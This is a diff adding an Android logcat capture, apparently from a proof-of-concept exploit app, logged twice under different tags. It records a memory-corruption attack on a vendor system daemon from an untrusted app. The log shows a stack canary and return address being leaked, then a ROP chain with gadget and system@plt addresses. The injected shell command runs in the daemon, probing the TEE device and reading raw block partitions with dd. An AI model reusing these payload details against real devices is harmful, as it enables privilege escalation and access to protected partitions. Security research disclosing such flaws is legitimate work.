@@ -1,0 +1,103 @@
+--------- beginning of main
+12-16 16:44:17.194 10777 10797 I SSMPOC  : SSM_POC stage=4 overflow_mode=1 uid=10127 pid=10777
+12-16 16:44:17.194 10777 10797 I SSMPOC  : SSM_SELINUX u:r:untrusted_app:s0:c127,c256,c512,c768
+12-16 16:44:17.196 10777 10797 I SSMPOC  : SSM_SERVICE ok handle=0xf06c6bb0
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_LAYOUT base=0xc3a4e000 dl_ok=1 fname=/data/app/~~XYJZ-CVxYRTQ44998Xmqzw==/com.ssmpoc.probe-POoh4pTU3u4crdxO5pCZfg==/lib/arm/libsysctl_v11.so
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_VTABLE_RANGE start=0xc3ac7844 end=0xc3ac7dac
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_VPTR idx=0 ptr=0xc3ac7850 in_vtable=1
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_VTABLE vptr[0] slot=30 readSysfs
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_VTABLE vptr[0] slot=32 writeSysfsBin
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_VTABLE vptr[0] slot=43 getBootEnv
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_VTABLE vptr[0] slot=181 sysSSMReadNTypes
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_VTABLE vptr[0] slot=182 sysSSMWriteNTypes
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_VPTR idx=1 ptr=0xc3ac7d3c in_vtable=1
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_VPTR idx=2 ptr=0xc3ac7d54 in_vtable=1
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_DISPATCH read_slot=181 write_slot=182 writebin_slot=32 getenv_slot=43 readsysfs_slot=30
+12-16 16:44:17.203 10777 10797 I SSMPOC  : SSM_READ off=0 transport_ok=1 value=0x00000000
+12-16 16:44:17.204 10777 10797 I SSMPOC  : SSM_READ off=4 transport_ok=1 value=0x00000000
+12-16 16:44:17.204 10777 10797 I SSMPOC  : SSM_READ off=8 transport_ok=1 value=0x008a0000
+12-16 16:44:17.204 10777 10797 I SSMPOC  : SSM_READ off=12 transport_ok=1 value=0x00000000
+12-16 16:44:17.226 10777 10797 I SSMPOC  : SSM_READ off=1476 transport_ok=1 value=0x00000000
+12-16 16:44:17.228 10777 10797 I SSMPOC  : SSM_LEAK_WRITE transport_ok=1 ret=0x00000000
+12-16 16:44:17.229 10777 10797 I SSMPOC  : SSM_LEAK_RAW read_ok=1 w0=0x41414141 w1=0x58d41dfb w2=0xea17a2f8 w3=0x0b16ed1b
+12-16 16:44:17.229 10777 10797 I SSMPOC  : SSM_LEAK canary=0x58d41dfb saved_r4=0xea17a2f8 saved_lr=0x0b16ed1b pie_base_est=0x0b140000 lr_offset=0x2ed1a sentinel_ok=1 plausible=1
+12-16 16:44:17.229 10777 10797 I SSMPOC  : SSM_ROP_PAYLOAD daemon_base=0x0b140000 app_base=0xc3a4e000 canary=0x58d41dfb N=1480 cmd_len=1396 pop8=0x0b172ea5 call=0x0b16d565 system_plt=0x0b19dd60 cmd="P=/mnt/vendor/param/pq; T=$P/tee_probe; M=$P/ssm_rop_proof_s4; : > $T; : > $M; S="SECTION probe start
+12-16 16:44:17.229 10777 10797 I SSMPOC  : ";
+12-16 16:44:17.229 10777 10797 I SSMPOC  : S="$S$( echo SECTION id attempt; /vendor/bin/id 2>&1; echo id_rc=$? )
+12-16 16:44:17.229 10777 10797 I SSMPOC  : ";
+12-16 16:44:17.229 10777 10797 I SSMPOC  : S="$S$( echo SECTION awk control; /vendor/bin/awk 'BEGIN{print 424242}' 2>&1; echo awk_rc=$? )
+12-16 16:44:17.229 10777 10797 I SSMPOC  : ";
+12-16 16:44:17.229 10777 10797 I SSMPOC  : S="$S$( echo SECTION proc status; /vendor/bin/awk '/^(Name|Uid|Gid):/{print}' /proc/self/status 2>&1; echo status_rc=$? )
+12-16 16:44:17.229 10777 10797 I SSMPOC  : ";
+12-16 16:44:17.229 10777 10797 I SSMPOC  : S="$S$( echo SECTION attr current; /vendor/bin/awk '{print}' /proc/self/attr/current 2>&1; echo attr_rc=$? )
+12-16 16:44:17.229 10777 10797 I SSMPOC  : ";
+12-16 16:44:17.229 10777 10797 I SSMPOC  : S="$S$( echo SECTION ls attempts; /vendor/bin/ls -lZ /dev/tee0 2>&1; echo ls_tee0_rc=$?; /vendor/bin/ls -lZ /dev/block/by-name/env /dev/block/by-name/misc 2>&1; echo ls_blk_rc=$? )
+12-16 16:44:17.229 10777 10797 I SSMPOC  : ";
+12-16 16:44:17.229 10777 10797 I SSMPOC  : S="$S$( echo SECTION tee0 open tests; ( : <>/dev/tee0 ) 2>&1; echo tee_open_rw_rc=$?; ( : >/dev/tee0 ) 2>&1; echo tee_open_w_rc=$?; ( : < /dev/tee0 ) 2>&1; echo tee_open_
+12-16 16:44:17.263 10777 10797 I SSMPOC  : SSM_ROP_STAGE write_transport_ok=1 verify_ok=1
+12-16 16:44:17.263 10777 10797 I SSMPOC  : SSM_ROP_FIRE calling sysSSMReadNTypes(0,1480,0)
+12-16 16:44:17.483 10777 10797 I SSMPOC  : SSM_ROP_RETURN transport_ok=0 value=0x00000000
+12-16 16:44:17.735 10777 10797 I SSMPOC  : SSM_ROP_RECONNECT attempts=1 ok=1
+12-16 16:44:17.735 10777 10797 I SSMPOC  : SSM_ROP_MARKER path=/mnt/vendor/param/pq/ssm_rop_proof_s4 transport_ok=1 result=0 got=1 ok=1 value="ROP_PROOF_OK"
+12-16 16:44:17.736 10777 10797 I SSMPOC  : SSM_TEE_PROBE_BEGIN transport_ok=1 result=0 got=1 size=0
+12-16 16:44:17.736 10777 10797 I SSMPOC  : 
+12-16 16:44:17.736 10777 10797 I SSMPOC  : SSM_TEE_PROBE_END
+12-16 16:44:17.736 10777 10797 I SSMPOC  : SSM_BLK_PROBE transport_ok=1 result=0 got=1 size=0 value="" hex=""
+12-16 16:44:17.826 10777 10797 I SSMPOC  : SSM_ROP_RESTORE write_transport_ok=1 read_ok=1 ok=1
+12-16 16:44:17.826 10777 10797 I SSMPOC  : SSM_RESULT stage=4 rop=ok marker=ROP_PROOF_OK probe=failed restored=1
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_POC stage=4 overflow_mode=1 uid=10127 pid=10777
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_SELINUX u:r:untrusted_app:s0:c127,c256,c512,c768
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_SERVICE ok handle=0xf06c6bb0
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_LAYOUT base=0xc3a4e000 dl_ok=1 fname=/data/app/~~XYJZ-CVxYRTQ44998Xmqzw==/com.ssmpoc.probe-POoh4pTU3u4crdxO5pCZfg==/lib/arm/libsysctl_v11.so
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_VTABLE_RANGE start=0xc3ac7844 end=0xc3ac7dac
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_VPTR idx=0 ptr=0xc3ac7850 in_vtable=1
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_VTABLE vptr[0] slot=30 readSysfs
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_VTABLE vptr[0] slot=32 writeSysfsBin
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_VTABLE vptr[0] slot=43 getBootEnv
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_VTABLE vptr[0] slot=181 sysSSMReadNTypes
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_VTABLE vptr[0] slot=182 sysSSMWriteNTypes
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_VPTR idx=1 ptr=0xc3ac7d3c in_vtable=1
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_VPTR idx=2 ptr=0xc3ac7d54 in_vtable=1
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_DISPATCH read_slot=181 write_slot=182 writebin_slot=32 getenv_slot=43 readsysfs_slot=30
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_READ off=0 transport_ok=1 value=0x00000000
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_READ off=4 transport_ok=1 value=0x00000000
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_READ off=8 transport_ok=1 value=0x008a0000
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_READ off=12 transport_ok=1 value=0x00000000
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_READ off=1476 transport_ok=1 value=0x00000000
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_LEAK_WRITE transport_ok=1 ret=0x00000000
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_LEAK_RAW read_ok=1 w0=0x41414141 w1=0x58d41dfb w2=0xea17a2f8 w3=0x0b16ed1b
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_LEAK canary=0x58d41dfb saved_r4=0xea17a2f8 saved_lr=0x0b16ed1b pie_base_est=0x0b140000 lr_offset=0x2ed1a sentinel_ok=1 plausible=1
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_ROP_PAYLOAD daemon_base=0x0b140000 app_base=0xc3a4e000 canary=0x58d41dfb N=1480 cmd_len=1396 pop8=0x0b172ea5 call=0x0b16d565 system_plt=0x0b19dd60 cmd="P=/mnt/vendor/param/pq; T=$P/tee_probe; M=$P/ssm_rop_proof_s4; : > $T; : > $M; S="SECTION probe start
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION id attempt; /vendor/bin/id 2>&1; echo id_rc=$? )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION awk control; /vendor/bin/awk 'BEGIN{print 424242}' 2>&1; echo awk_rc=$? )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION proc status; /vendor/bin/awk '/^(Name|Uid|Gid):/{print}' /proc/self/status 2>&1; echo status_rc=$? )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION attr current; /vendor/bin/awk '{print}' /proc/self/attr/current 2>&1; echo attr_rc=$? )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION ls attempts; /vendor/bin/ls -lZ /dev/tee0 2>&1; echo ls_tee0_rc=$?; /vendor/bin/ls -lZ /dev/block/by-name/env /dev/block/by-name/misc 2>&1; echo ls_blk_rc=$? )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION tee0 open tests; ( : <>/dev/tee0 ) 2>&1; echo tee_open_rw_rc=$?; ( : >/dev/tee0 ) 2>&1; echo tee_open_w_rc=$?; ( : < /dev/tee0 ) 2>&1; echo tee_open_r_rc=$? )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION block open tests; ( : < /dev/block/by-name/env ) 2>&1; echo blk_env_open_rc=$?; ( : < /dev/block/by-name/misc ) 2>&1; echo blk_misc_open_rc=$? )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION block read test; ( IFS= read -r -n 16 V < /dev/block/by-name/env; echo blk_env_read_rc=$? len=${#V} ) 2>&1 )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION dd attempt; /vendor/bin/dd if=/dev/block/by-name/env of=$P/blk_probe bs=1 count=16 2>&1; echo dd_env_rc=$? )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : S="$S$( echo SECTION probe end )
+12-16 16:44:17.826 10777 10797 I F01POC  : ";
+12-16 16:44:17.826 10777 10797 I F01POC  : printf '%s' "$S" > $T; echo ROP_PROOF_OK > $M"
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_ROP_STAGE write_transport_ok=1 verify_ok=1
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_ROP_FIRE calling sysSSMReadNTypes(0,1480,0)
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_ROP_RETURN transport_ok=0 value=0x00000000
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_ROP_RECONNECT attempts=1 ok=1
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_ROP_MARKER path=/mnt/vendor/param/pq/ssm_rop_proof_s4 transport_ok=1 result=0 got=1 ok=1 value="ROP_PROOF_OK"
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_TEE_PROBE_BEGIN transport_ok=1 result=0 got=1 size=0
+12-16 16:44:17.826 10777 10797 I F01POC  : 
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_TEE_PROBE_END
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_BLK_PROBE transport_ok=1 result=0 got=1 size=0 value="" hex=""
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_ROP_RESTORE write_transport_ok=1 read_ok=1 ok=1
+12-16 16:44:17.826 10777 10797 I F01POC  : SSM_RESULT stage=4 rop=ok marker=ROP_PROOF_OK probe=failed restored=1
